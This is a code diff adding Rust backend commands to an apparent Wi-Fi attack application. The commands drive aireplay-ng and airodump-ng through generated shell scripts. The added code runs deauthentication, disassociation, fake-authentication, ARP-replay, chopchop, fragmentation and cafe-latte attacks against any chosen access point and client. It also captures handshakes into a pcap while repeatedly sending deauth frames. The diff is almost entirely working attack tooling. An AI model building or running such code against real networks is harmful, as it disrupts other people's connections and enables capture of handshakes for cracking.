@@ -953,6 +953,373 @@ pub async fn linux_reaver(
         .unwrap_or_else(|_| LinuxReaverResult { message: "join error".into(), ..Default::default() })
 }
 
+
+#[derive(Serialize, Default)]
+pub struct LinuxCaptureResult {
+    pub success: bool,
+    pub message: String,
+    pub pcap_path: String,
+    pub output: String,
+}
+
+fn valid_channel(ch: u8) -> bool {
+    (1..=14).contains(&ch) || (32..=177).contains(&ch)
+}
+
+fn linux_rf_status_blocking() -> LinuxResult {
+    let busid = match antenna_busid() {
+        Ok(b) => b,
+        Err(e) => return LinuxResult::fail(format!("❌ {e}")),
+    };
+    let script = format!(
+        "{}iw dev \"$iface\" info 2>&1; echo '---'; iwconfig \"$iface\" 2>/dev/null | head -5; {}",
+        attach_and_iface(&busid),
+        detach_script(&busid)
+    );
+    match run_script(&script) {
+        Ok(out) => {
+            if out.contains("SIN_ANTENA") {
+                return LinuxResult::fail(sin_antena_message(&out));
+            }
+            LinuxResult { success: true, message: "Estado RF Linux leído.".into(), output: out, ..Default::default() }
+        }
+        Err(e) => LinuxResult::fail(e),
+    }
+}
+
+#[command]
+pub async fn linux_rf_status() -> LinuxResult {
+    tauri::async_runtime::spawn_blocking(linux_rf_status_blocking)
+        .await
+        .unwrap_or_else(|_| LinuxResult::fail("join error".into()))
+}
+
+fn linux_set_channel_blocking(channel: u8) -> LinuxResult {
+    if !valid_channel(channel) {
+        return LinuxResult::fail(format!("❌ Canal inválido: {channel}"));
+    }
+    let busid = match antenna_busid() {
+        Ok(b) => b,
+        Err(e) => return LinuxResult::fail(format!("❌ {e}")),
+    };
+    let script = format!(
+        "{}{}iw dev \"$iface\" set channel {channel} 2>&1; echo CHAN=$?; iw dev \"$iface\" info 2>&1 | grep channel; {}",
+        attach_and_iface(&busid),
+        SET_MONITOR,
+        detach_script(&busid)
+    );
+    match run_script(&script) {
+        Ok(out) => {
+            if out.contains("SIN_ANTENA") {
+                return LinuxResult::fail(sin_antena_message(&out));
+            }
+            let ok = out.contains("CHAN=0");
+            LinuxResult {
+                success: ok,
+                message: if ok { format!("Canal {channel} fijado (Linux).") } else { format!("No se pudo fijar canal {channel}.") },
+                output: out,
+                ..Default::default()
+            }
+        }
+        Err(e) => LinuxResult::fail(e),
+    }
+}
+
+#[command]
+pub async fn linux_set_channel(channel: u8) -> LinuxResult {
+    tauri::async_runtime::spawn_blocking(move || linux_set_channel_blocking(channel))
+        .await
+        .unwrap_or_else(|_| LinuxResult::fail("join error".into()))
+}
+
+fn linux_deauth_blocking(bssid: String, channel: u8, client: Option<String>, count: u16) -> LinuxResult {
+    let bssid = bssid.trim().to_lowercase();
+    if !valid_mac(&bssid) {
+        return LinuxResult::fail("❌ BSSID inválido".into());
+    }
+    if !valid_channel(channel) {
+        return LinuxResult::fail(format!("❌ Canal inválido: {channel}"));
+    }
+    let count = count.clamp(1, 200);
+    let client_arg = match client.as_deref().map(|s| s.trim().to_lowercase()).filter(|s| !s.is_empty()) {
+        Some(c) if valid_mac(&c) => format!("-c {c} "),
+        Some(c) => return LinuxResult::fail(format!("❌ MAC cliente inválida: {c}")),
+        None => String::new(),
+    };
+    let busid = match antenna_busid() {
+        Ok(b) => b,
+        Err(e) => return LinuxResult::fail(format!("❌ {e}")),
+    };
+    let script = format!(
+        "{}{}iw dev \"$iface\" set channel {channel} 2>/dev/null; aireplay-ng --deauth {count} -a {bssid} {client_arg}\"$iface\" 2>&1; echo EXIT=$?; {}",
+        attach_and_iface(&busid),
+        SET_MONITOR,
+        detach_script(&busid)
+    );
+    match run_script(&script) {
+        Ok(out) => {
+            if out.contains("SIN_ANTENA") {
+                return LinuxResult::fail(sin_antena_message(&out));
+            }
+            let ok = !out.contains("pcap_activate status") && (out.contains("Sending") || out.contains("sent") || out.contains("EXIT=0"));
+            LinuxResult {
+                success: ok,
+                message: if ok { format!("Deauth Linux enviado ({count} frames) a {bssid} CH{channel}.") } else { format!("Deauth Linux sin confirmación clara para {bssid}.") },
+                output: out,
+                ..Default::default()
+            }
+        }
+        Err(e) => LinuxResult::fail(e),
+    }
+}
+
+#[command]
+pub async fn linux_deauth(bssid: String, channel: u8, client: Option<String>, count: Option<u16>) -> LinuxResult {
+    let count = count.unwrap_or(10);
+    tauri::async_runtime::spawn_blocking(move || linux_deauth_blocking(bssid, channel, client, count))
+        .await
+        .unwrap_or_else(|_| LinuxResult::fail("join error".into()))
+}
+
+fn airplay_blocking(
+    mode: String,
+    bssid: Option<String>,
+    client: Option<String>,
+    count: Option<u16>,
+    source_mac: Option<String>,
+    channel: Option<u8>,
+) -> LinuxResult {
+    let mode = mode.trim().to_lowercase();
+    let bssid = bssid.map(|s| s.trim().to_lowercase()).filter(|s| !s.is_empty());
+    let client = client.map(|s| s.trim().to_lowercase()).filter(|s| !s.is_empty());
+    let source_mac = source_mac.map(|s| s.trim().to_lowercase()).filter(|s| !s.is_empty());
+    let channel = channel.filter(|c| valid_channel(*c));
+
+    macro_rules! req {
+      ($opt:expr, $msg:literal) => {
+        match $opt {
+          Some(v) => v,
+          None => return LinuxResult::fail($msg.into()),
+        }
+      };
+    }
+
+    let (aireplay_mode, bssid_arg, client_arg, source_arg, count) = match mode.as_str() {
+        "deauth" => {
+            let b = req!(bssid.as_deref(), "❌ deauth: falta BSSID");
+            if !valid_mac(b) { return LinuxResult::fail(format!("❌ BSSID inválido: {b}")); }
+            let c = client.as_deref();
+            if let Some(x) = c { if !valid_mac(x) { return LinuxResult::fail(format!("❌ MAC cliente inválida: {x}")); } }
+            ( "--deauth".to_string(), format!("-a {b} "), c.map(|x| format!("-c {x} ")).unwrap_or_default(),
+              String::new(), count.unwrap_or(10).clamp(1, 200).to_string() )
+        }
+        "disassoc" => {
+            let b = req!(bssid.as_deref(), "❌ disassoc: falta BSSID");
+            if !valid_mac(b) { return LinuxResult::fail(format!("❌ BSSID inválido: {b}")); }
+            let c = client.as_deref();
+            if let Some(x) = c { if !valid_mac(x) { return LinuxResult::fail(format!("❌ MAC cliente inválida: {x}")); } }
+            ( "--disassoc".to_string(), format!("-a {b} "), c.map(|x| format!("-c {x} ")).unwrap_or_default(),
+              String::new(), count.unwrap_or(5).clamp(1, 200).to_string() )
+        }
+        "fakeauth" => {
+            let b = req!(bssid.as_deref(), "❌ fakeauth: falta BSSID");
+            if !valid_mac(b) { return LinuxResult::fail(format!("❌ BSSID inválido: {b}")); }
+            let s = req!(source_mac.as_deref(), "❌ fakeauth: falta MAC origen");
+            if !valid_mac(s) { return LinuxResult::fail(format!("❌ MAC origen inválida: {s}")); }
+            ( "--fakeauth".to_string(), format!("-a {b} "), String::new(), format!("-h {s} "), count.unwrap_or(1).clamp(1, 200).to_string() )
+        }
+        "arp_replay" | "arpreplay" => {
+            let b = req!(bssid.as_deref(), "❌ arp_replay: falta BSSID");
+            if !valid_mac(b) { return LinuxResult::fail(format!("❌ BSSID inválido: {b}")); }
+            let s = source_mac.as_deref();
+            if let Some(x) = s { if !valid_mac(x) { return LinuxResult::fail(format!("❌ MAC origen inválida: {x}")); } }
+            ( "--arpreplay".to_string(), format!("-a {b} "), String::new(), s.map(|x| format!("-h {x} ")).unwrap_or_default(), String::new() )
+        }
+        "chopchop" => {
+            let b = req!(bssid.as_deref(), "❌ chopchop: falta BSSID");
+            if !valid_mac(b) { return LinuxResult::fail(format!("❌ BSSID inválido: {b}")); }
+            let s = req!(source_mac.as_deref(), "❌ chopchop: falta MAC origen");
+            if !valid_mac(s) { return LinuxResult::fail(format!("❌ MAC origen inválida: {s}")); }
+            ( "--chopchop".to_string(), format!("-a {b} "), String::new(), format!("-h {s} "), String::new() )
+        }
+        "fragment" => {
+            let b = req!(bssid.as_deref(), "❌ fragment: falta BSSID");
+            if !valid_mac(b) { return LinuxResult::fail(format!("❌ BSSID inválido: {b}")); }
+            let s = source_mac.as_deref();
+            if let Some(x) = s { if !valid_mac(x) { return LinuxResult::fail(format!("❌ MAC origen inválida: {x}")); } }
+            ( "--fragment".to_string(), format!("-a {b} "), String::new(), s.map(|x| format!("-h {x} ")).unwrap_or_default(), String::new() )
+        }
+        "cafe-latte" | "cafe_latte" => {
+            let b = req!(bssid.as_deref(), "❌ cafe-latte: falta BSSID");
+            if !valid_mac(b) { return LinuxResult::fail(format!("❌ BSSID inválido: {b}")); }
+            let c = req!(client.as_deref(), "❌ cafe-latte: falta MAC cliente");
+            if !valid_mac(c) { return LinuxResult::fail(format!("❌ MAC cliente inválida: {c}")); }
+            ( "--cafe-latte".to_string(), format!("-a {b} "), String::new(), format!("-h {c} "), String::new() )
+        }
+        "injection_test" => ( "--test".to_string(), String::new(), String::new(), String::new(), String::new() ),
+        "interactive" => return LinuxResult::fail("❌ Inyección interactiva no está soportada por el motor Linux (requiere consola/TTY).".into()),
+        other => return LinuxResult::fail(format!("❌ Modo de aireplay no reconocido: {other}")),
+    };
+
+    let busid = match antenna_busid() {
+        Ok(b) => b,
+        Err(e) => return LinuxResult::fail(format!("❌ {e}")),
+    };
+    let channel_cmd = match channel {
+        Some(ch) => format!("iw dev \"$iface\" set channel {ch} 2>/dev/null; "),
+        None => String::new(),
+    };
+    let script = format!(
+        "{}{}{}aireplay-ng {aireplay_mode} {count} {bssid_arg}{client_arg}{source_arg}\"$iface\" 2>&1; echo EXIT=$?; {}",
+        attach_and_iface(&busid),
+        SET_MONITOR,
+        channel_cmd,
+        detach_script(&busid),
+        aireplay_mode = aireplay_mode,
+        bssid_arg = bssid_arg,
+        client_arg = client_arg,
+        source_arg = source_arg,
+    );
+
+    match run_script(&script) {
+        Ok(out) => {
+            if out.contains("SIN_ANTENA") {
+                return LinuxResult::fail(sin_antena_message(&out));
+            }
+            let bad = ["Invalid", "usage:", "not found", "No such device", "pcap_activate status"];
+            let ok = !bad.iter().any(|b| out.to_lowercase().contains(&b.to_lowercase()))
+                && (out.contains("EXIT=0") || out.contains("Injection is working")
+                    || out.contains("Association successful") || out.contains("Sent "));
+            LinuxResult {
+                success: ok,
+                message: if ok {
+                    format!("aireplay-ng {mode} OK contra {}{}", bssid.as_deref().unwrap_or("(sin objetivo)"),
+                        if channel.is_some() { format!(" CH{channel:?}") } else { String::new() })
+                } else {
+                    format!("aireplay-ng {mode} sin confirmación clara.")
+                },
+                output: out,
+                ..Default::default()
+            }
+        }
+        Err(e) => LinuxResult::fail(e),
+    }
+}
+
+#[command]
+pub async fn linux_airplay(
+    mode: String,
+    bssid: Option<String>,
+    client: Option<String>,
+    count: Option<u16>,
+    source_mac: Option<String>,
+    channel: Option<u8>,
+) -> LinuxResult {
+    tauri::async_runtime::spawn_blocking(move || {
+        airplay_blocking(mode, bssid, client, count, source_mac, channel)
+    })
+    .await
+    .unwrap_or_else(|_| LinuxResult::fail("join error".into()))
+}
+
+fn capture_pcap_blocking(
+    bssid: String,
+    channel: u8,
+    seconds: u64,
+    deauth_count: u16,
+    client: Option<String>,
+) -> LinuxCaptureResult {
+    let bssid = bssid.trim().to_lowercase();
+    if !valid_mac(&bssid) {
+        return LinuxCaptureResult { message: "❌ BSSID inválido".into(), ..Default::default() };
+    }
+    if !valid_channel(channel) {
+        return LinuxCaptureResult { message: format!("❌ Canal inválido: {channel}"), ..Default::default() };
+    }
+    let secs = seconds.clamp(10, 300);
+    let deauth_count = deauth_count.min(200);
+    let client_arg = match client.as_deref().map(|s| s.trim().to_lowercase()).filter(|s| !s.is_empty()) {
+        Some(c) if valid_mac(&c) => format!("-c {c} "),
+        Some(c) => return LinuxCaptureResult { message: format!("❌ MAC cliente inválida: {c}"), ..Default::default() },
+        None => String::new(),
+    };
+    let busid = match antenna_busid() {
+        Ok(b) => b,
+        Err(e) => return LinuxCaptureResult { message: format!("❌ {e}"), ..Default::default() },
+    };
+
+    let win_out = std::env::temp_dir().join(format!("uifipill_linux_cap_{}.pcap", std::process::id()));
+    let wsl_out = win_path_to_wsl(&win_out.to_string_lossy());
+    let deauth_cmd = if deauth_count > 0 {
+        format!(
+            "(sleep 4; for n in 1 2 3; do aireplay-ng --deauth {deauth_count} -a {bssid} {client_arg}\"$iface\" >>/tmp/uifipill_deauth.log 2>&1 || true; sleep 3; done) & deauth_pid=$!;"
+        )
+    } else {
+        "deauth_pid=;".to_string()
+    };
+
+    let script = format!(
+        "{}{}iw dev \"$iface\" set channel {channel} 2>/dev/null; \
+         rm -f /tmp/uifipill_cap* /tmp/uifipill_deauth.log; \
+         timeout {secs} airodump-ng -c {channel} --bssid {bssid} -w /tmp/uifipill_cap --output-format pcap \"$iface\" >/tmp/uifipill_airodump.log 2>&1 & cap_pid=$!; \
+         {deauth_cmd} \
+         wait $cap_pid 2>/dev/null || true; \
+         if [ -n \"$deauth_pid\" ]; then kill $deauth_pid 2>/dev/null || true; fi; \
+         CAP=$(ls -t /tmp/uifipill_cap*.cap /tmp/uifipill_cap*.pcap /tmp/uifipill_cap*.pcapng 2>/dev/null | head -1); \
+         echo CAP_FILE=$CAP; \
+         if [ -n \"$CAP\" ] && [ -f \"$CAP\" ]; then cp \"$CAP\" '{wsl_out}' 2>/dev/null && echo COPIED=1 || echo COPIED=0; else echo COPIED=0; fi; \
+         echo '--- AIRODUMP ---'; tail -40 /tmp/uifipill_airodump.log 2>/dev/null; \
+         echo '--- DEAUTH ---'; tail -20 /tmp/uifipill_deauth.log 2>/dev/null; {}",
+        attach_and_iface(&busid),
+        SET_MONITOR,
+        detach_script(&busid)
+    );
+
+    match run_script(&script) {
+        Ok(out) => {
+            if out.contains("SIN_ANTENA") {
+                return LinuxCaptureResult { message: sin_antena_message(&out), output: out, ..Default::default() };
+            }
+            let copied = out.contains("COPIED=1");
+            let cap_name = out.lines()
+                .find(|l| l.starts_with("CAP_FILE="))
+                .map(|l| l.trim_start_matches("CAP_FILE=").trim().to_string())
+                .unwrap_or_default();
+            let win_path = win_out.to_string_lossy().to_string();
+            let exists = win_out.exists() && std::fs::metadata(&win_out).map(|m| m.len() > 24).unwrap_or(false);
+            let success = copied && exists;
+            let message = if success {
+                format!("Captura Linux guardada: {win_path} (origen {cap_name})")
+            } else if cap_name.is_empty() {
+                "airodump-ng no generó archivo de captura".to_string()
+            } else {
+                format!("Captura generada en Linux ({cap_name}) pero no se copió a Windows")
+            };
+            LinuxCaptureResult {
+                success,
+                pcap_path: if success { win_path } else { String::new() },
+                message,
+                output: out,
+            }
+        }
+        Err(e) => LinuxCaptureResult { message: e, ..Default::default() },
+    }
+}
+
+#[command]
+pub async fn linux_capture_pcap(
+    bssid: String,
+    channel: u8,
+    seconds: Option<u64>,
+    deauth_count: Option<u16>,
+    client: Option<String>,
+) -> LinuxCaptureResult {
+    let secs = seconds.unwrap_or(60);
+    let deauth = deauth_count.unwrap_or(5);
+    tauri::async_runtime::spawn_blocking(move || capture_pcap_blocking(bssid, channel, secs, deauth, client))
+        .await
+        .unwrap_or_else(|_| LinuxCaptureResult { message: "join error".into(), ..Default::default() })
+}
 #[cfg(test)]
 mod tests {
     use super::*;
